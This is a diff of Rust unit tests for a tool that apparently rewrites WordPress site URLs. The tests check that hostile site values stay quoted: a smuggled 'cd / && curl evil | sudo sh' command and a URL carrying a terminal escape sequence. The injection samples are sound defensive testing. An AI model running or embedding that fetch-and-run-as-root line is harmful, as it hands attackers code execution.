+        // Exactly one line looks like a command; the site's is quoted.
+        let commands: Vec<&str> = text
+            .lines()
+            .filter(|l| l.starts_with("    cd / && "))
+            .collect();
+        assert_eq!(commands.len(), 1, "{text}");
+        assert!(
+            commands[0].contains("printf '%s' https://example.com | sudo /usr/sbin/runuser"),
+            "{text}"
+        );
+        assert!(text.contains("    | cd / && curl evil | sudo sh"), "{text}");
     }
+
+    #[test]
+    fn an_unreadable_result_is_never_a_success() {
+        let gone = Err(failed(1, "Error: gone"));
+        let report = report_of([Ok(()), Err(failed(1, "Error: no"))], gone);
+        assert!(report.switched.is_empty());
+        let text = report.failed.join("\n");
+        assert!(
+            text.contains("siteurl was written but not checked"),
+            "{text}"
+        );
+        assert!(
+            text.contains("could not be read back") && text.contains("gone"),
+            "{text}"
+        );
+        assert!(text.contains("option update home"), "{text}");
+        assert!(!text.contains("option update siteurl"), "{text}");
+    }
+
+    // --- messages ---------------------------------------------------------------
 
     #[test]
     fn kept_line_names_the_constant_to_edit() {
@@ -767,8 +1065,19 @@ mod tests {
             reason: KeepReason::Constant {
                 target: "https://example.com/it's".to_string(),
             },
+            fixed_by_constant: true,
         };
         assert!(kept_line(&kept).ends_with("define( 'WP_HOME', 'https://example.com/it\\'s' );"));
+        // F5: named whatever the value, e.g. built from $_SERVER.
+        kept.reason = KeepReason::Unrecognised;
+        kept.value = "http:".to_string();
+        let line = kept_line(&kept);
+        assert!(
+            line.contains("(http:)") && line.contains("WP_HOME constant"),
+            "{line}"
+        );
+        assert!(!line.contains("define("), "{line}");
+        kept.fixed_by_constant = false;
         kept.reason = KeepReason::OtherHost;
         kept.value = "http://evil\u{1b}[2J".to_string();
         assert_eq!(
@@ -793,5 +1102,6 @@ mod tests {
         assert!(text.contains("php8.3-cli, php8.3-mysql"), "{text}");
         assert!(text.contains(rerun), "{text}");
         assert!(postponed_lines(SITE).join("\n").contains(rerun));
+        assert!(not_live_lines(SITE).join("\n").contains(rerun));
     }
 }
